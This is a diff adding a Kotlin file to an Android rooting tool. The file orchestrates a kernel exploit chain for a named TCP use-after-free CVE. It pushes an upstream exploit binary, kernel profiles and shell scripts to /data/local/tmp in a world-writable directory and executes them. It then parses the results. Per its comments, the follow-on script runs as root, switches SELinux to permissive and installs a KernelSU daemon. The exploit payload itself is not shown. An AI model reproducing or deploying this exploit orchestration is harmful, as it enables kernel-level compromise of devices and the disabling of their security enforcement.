@@ -1,0 +1,236 @@
+package com.extractkit.app
+
+import android.content.Context
+import java.util.concurrent.LinkedBlockingQueue
+import java.util.concurrent.TimeUnit
+import kotlinx.coroutines.CancellationException
+import kotlinx.coroutines.currentCoroutineContext
+import kotlinx.coroutines.ensureActive
+
+/**
+ * 第五条链：CVE-2026-143204（TCP out-of-order-queue UAF，Use-After-Rebirth）。
+ *
+ * 与 53361/99491 的差别：载荷本身不是我们写的，是上游 AwesomeHyper/CVE-2026-143204
+ * 的 `uar`（静态链接、无依赖、C 源）。它按 profile 里的 38 个字段干活，跑完并不退出
+ * （拿到 uid0 后进 `for(;;) pause()`），所以这里不能像 53361 那样「等引擎自然结束」。
+ *
+ * 分工固定为：
+ *   1. run.sh（uid 2000）钉四个 sha、起 `uar --profile`、轮询 /proc/modules；
+ *   2. uar 打穿内核后 fork 出 post.sh（uid 0），post.sh 打开 permissive、跑 stage/ksu_stage.sh
+ *      的 late-load 阶梯、写 post.result，最后 kill 掉永挂的 uar；
+ *   3. run.sh 把 uar/post 的尾部日志转出来，按 /proc/modules 给 EK143204_RESULT。
+ *
+ * 复用的是 99491/99235 那条现成的 ksu_stage.sh（946 行，late-load 阶梯 + 注册 + 恢复
+ * enforcing），不在 143204 目录里再抄一份。
+ *
+ * 现阶段的已知边界（真机未验证）：
+ *  - profile 全部是离线从 boot 镜像生成，tested=false、verified=0；
+ *  - 上游内核开 PANIC_ON_OOPS，写原语 miss 会直接重启（作者在 6.12.58 上 22 次/boot 为上限）；
+ *  - phle_kobj_delta 全部置 0 ⇒ vivo 的 hooks_defend 门与 sys_exit tracepoint 只读探针整段跳过。
+ */
+internal object Ek143204 {
+
+    const val DIR = "/data/local/tmp/ek143204"
+
+    private const val UAR_ASSET = "payload/ek143204/uar"
+    private const val RUN_ASSET = "payload/ek143204/ek143204_run.sh"
+    private const val POST_ASSET = "payload/ek143204/ek143204_post.sh"
+    /** 与 99491/99235 共用同一份 stage（不复制，避免两处实现漂移）。 */
+    private const val STAGE_ASSET = "stage/ksu_stage.sh"
+
+    private const val UAR = "$DIR/uar"
+    private const val PROFILE = "$DIR/profile.json"
+    private const val RUN = "$DIR/ek143204_run.sh"
+    private const val POST = "$DIR/post.sh"
+    private const val STAGE = "$DIR/ksu_stage.sh"
+
+    /** 上游默认 1800 s 运行上限，这里留同样的窗口；真机上多数时间花在堆编排与 late-load 重试。 */
+    private const val DEADLINE_SEC = 1800L
+
+    private const val EOF = "<<ek143204-eof>>"
+
+    private fun asset(ctx: Context, name: String): ByteArray? =
+        runCatching { ctx.assets.open(name).use { it.readBytes() } }.getOrNull()
+
+    suspend fun run(
+        ctx: Context,
+        managerPkg: String,
+        kernel: String,
+        log: (String) -> Unit,
+        onStage: (String) -> Unit,
+        onPhase: ((RunPhase) -> Unit)? = null,
+    ): Outcome {
+        val uar = asset(ctx, UAR_ASSET)
+            ?: return Outcome(false, "EK143204_NO_UAR", "apk 里缺少 $UAR_ASSET")
+        val runTpl = asset(ctx, RUN_ASSET)
+            ?: return Outcome(false, "EK143204_NO_RUN", "apk 里缺少 $RUN_ASSET")
+        val post = asset(ctx, POST_ASSET)
+            ?: return Outcome(false, "EK143204_NO_POST", "apk 里缺少 $POST_ASSET")
+        val stage = asset(ctx, STAGE_ASSET)
+            ?: return Outcome(false, "EK143204_NO_STAGE", "apk 里缺少 $STAGE_ASSET")
+        if (managerPkg.isBlank()) {
+            return Outcome(false, "EK143204_NO_MANAGER", "没有根管理器包名，装不了 ksud")
+        }
+
+        val hit = Ek143204Table.forRelease(kernel) ?: return Outcome(
+            false,
+            "EK143204_NO_KERNEL",
+            "143204 内置表里有 ${Ek143204Table.ENTRIES.size} 条 per-build profile（" +
+                Ek143204Table.summary() + "），这台（$kernel）不在表内。" +
+                "上游 uar 用 strcmp 整串比对 uname -r，差一个字符就拒跑，所以这里不做前缀/KMI 放宽：" +
+                "要么换一台表内的内核，要么用镜像的 kallsyms+BTF 新生成一份 profile",
+        )
+        val prof = asset(ctx, Ek143204Table.assetPath(hit))
+            ?: return Outcome(false, "EK143204_NO_PROFILE", "apk 里缺少 " + Ek143204Table.assetPath(hit))
+
+        // 四个字节钉：run.sh（uid 2000）在起 uar 之前逐个 sha256 比对；改了文件就对不上。
+        val run = renderRun(
+            String(runTpl, Charsets.UTF_8),
+            uarSha = sha256Hex(uar),
+            profileSha = sha256Hex(prof),
+            postSha = sha256Hex(post),
+            stageSha = sha256Hex(stage),
+        ).toByteArray(Charsets.UTF_8)
+
+        log("· ek143204: 内核 $kernel → ${hit.token}（${Ek143204Table.pretty(hit)}）· " + Ek143204Table.statusLabel(hit))
+        log("· ek143204: uar ${uar.size} B / profile ${prof.size} B / run ${run.size} B / post ${post.size} B / stage ${stage.size} B")
+        log("· ek143204: 管理器 $managerPkg（late-load 走 stage/ksu_stage.sh，与 99491 同一份）")
+
+        // 与 53361 同样的理由：$DIR 必须 0777（uid0 子进程无 CAP_DAC_OVERRIDE），
+        // 于是靠 run.sh 里那四个字面量 sha 钉住被 exec 的字节。
+        onPhase?.invoke(RunPhase.PREPARE)
+        val (mk, mkOut) = Shell.exec(
+            "echo id-probe; id; rm -rf $DIR 2>/dev/null; mkdir -p $DIR && chmod 777 $DIR; " +
+                "ls -ldn $DIR 2>&1; df -h /data 2>/dev/null | tail -n 1; " +
+                "grep -c ^processor /proc/cpuinfo 2>/dev/null",
+        )
+        log("· ek143204: 预检 " + mkOut.trim().replace("\n", " | "))
+        if (mk != 0) return Outcome(false, "EK143204_NO_DIR", "mkdir $DIR failed: $mkOut")
+
+        val pushes = listOf(
+            Triple(UAR, uar, true),
+            Triple(PROFILE, prof, false),
+            Triple(RUN, run, true),
+            Triple(POST, post, true),
+            Triple(STAGE, stage, true),
+        )
+        for ((path, bytes, exec) in pushes) {
+            val (rc, out) = Shell.pushFile(path, bytes, exec)
+            if (rc != 0) return Outcome(false, "EK143204_PUSH_FAILED", "push $path failed: $out")
+        }
+        log("✓ 推送完毕：" + pushes.size + " 个文件（" + DIR + "）")
+
+        onPhase?.invoke(RunPhase.EXEC)
+        val cmd = "EK143204_MGR=" + shellWord(managerPkg) + " EK143204_DIR=" + DIR +
+            " EK143204_TIMEOUT=" + (DEADLINE_SEC - 60) + " sh $RUN"
+        val session = Shell.stream(cmd, tracked = true)
+            ?: return Outcome(false, "EK143204_NO_SHELL", Shell.error() ?: "UserService 未连接")
+
+        val queue = LinkedBlockingQueue<String>()
+        val readError = java.util.concurrent.atomic.AtomicReference<String?>(null)
+        val reader = Thread {
+            try {
+                val br = java.io.BufferedReader(java.io.InputStreamReader(session.input, Charsets.UTF_8))
+                while (true) {
+                    val line = br.readLine() ?: break
+                    queue.put(line)
+                }
+            } catch (t: Throwable) {
+                readError.set(t.toString())
+            } finally {
+                runCatching { queue.put(EOF) }
+            }
+        }.apply {
+            isDaemon = true
+            name = "ek143204-reader"
+            start()
+        }
+
+        var result = ""
+        val notes = StringBuilder()
+        val deadline = System.currentTimeMillis() + DEADLINE_SEC * 1000L
+        var timedOut = false
+        var eof = false
+        try {
+            while (true) {
+                currentCoroutineContext().ensureActive()
+                val line = queue.poll(150, TimeUnit.MILLISECONDS)
+                if (line == null) {
+                    if (System.currentTimeMillis() > deadline) {
+                        timedOut = true
+                        break
+                    }
+                    continue
+                }
+                if (line == EOF) {
+                    eof = true
+                    if (readError.get() != null) log("! ek143204: log reader failed: " + readError.get())
+                    break
+                }
+                log(line)
+                when {
+                    line.startsWith("EK143204_RESULT=") -> result = line.removePrefix("EK143204_RESULT=")
+                    line.startsWith("EK143204_") -> notes.appendLine(line)
+                    line.startsWith("· 等待") -> onStage("143204 载荷运行中" + line.removePrefix("· 等待").substringBefore("："))
+                    line.startsWith("[post]") -> onStage("143204 装 ksud")
+                }
+            }
+        } finally {
+            cleanupQuietly { reader.interrupt() }
+            val cleanEof = eof && readError.get() == null
+            if (cleanEof) cleanupQuietly { session.close() } else cleanupQuietly { session.terminate() }
+        }
+
+        readError.get()?.let {
+            return Outcome(false, "EK143204_READ_ERROR", "log reader failed before clean EOF: $it\n" + LogFmt.tailLines(notes.toString()))
+        }
+        if (result.isEmpty()) {
+            val why = if (timedOut) "timeout after $DEADLINE_SEC s" else "no EK143204_RESULT line"
+            return Outcome(false, "EK143204_NO_VERDICT", why + "\n" + LogFmt.tailLines(notes.toString()))
+        }
+        val layers = ChainVerdict.parse(result)
+        val ok = layers.ok
+        val detail = buildString {
+            appendLine("ek143204 verdict: $result")
+            append(LogFmt.tailLines(notes.toString()))
+        }.trim()
+        if (!ok) log("! ek143204: $result")
+        val failCode = result.trim().substringBefore(' ')
+        val stageName = if (ok) "EK143204_OK" else "EK143204_" + failCode.uppercase().replace("-", "_").take(24)
+        return Outcome(
+            ok,
+            stageName,
+            detail,
+            verify = (listOf("EK143204_MGR=" + layers.mgrState) + notes.toString().lines().filter { it.startsWith("EK143204_") }).takeLast(12),
+        )
+    }
+
+    /** 只填四个 sha 占位符；模板里每一处都是 `VAR=__X_SHA__`，故只接受 64 位小写 hex。 */
+    internal fun renderRun(template: String, uarSha: String, profileSha: String, postSha: String, stageSha: String): String =
+        template
+            .replace("__UAR_SHA__", hashWord(uarSha))
+            .replace("__PROFILE_SHA__", hashWord(profileSha))
+            .replace("__POST_SHA__", hashWord(postSha))
+            .replace("__STAGE_SHA__", hashWord(stageSha))
+
+    private fun hashWord(v: String): String =
+        if (v.length == 64 && v.all { (it in '0'..'9') || (it in 'a'..'f') }) v else ""
+
+    private fun sha256Hex(bytes: ByteArray): String {
+        val md = java.security.MessageDigest.getInstance("SHA-256")
+        return md.digest(bytes).joinToString("") { b -> "%02x".format(b.toInt() and 0xff) }
+    }
+
+    private fun shellWord(v: String): String =
+        if (v.all { it.isLetterOrDigit() || it == '.' || it == '_' || it == '-' }) v
+        else "'" + v.replace("'", "'\\''") + "'"
+
+    private inline fun cleanupQuietly(block: () -> Unit) {
+        try {
+            block()
+        } catch (ce: CancellationException) {
+            throw ce
+        } catch (_: Throwable) {
+        }
+    }
+}
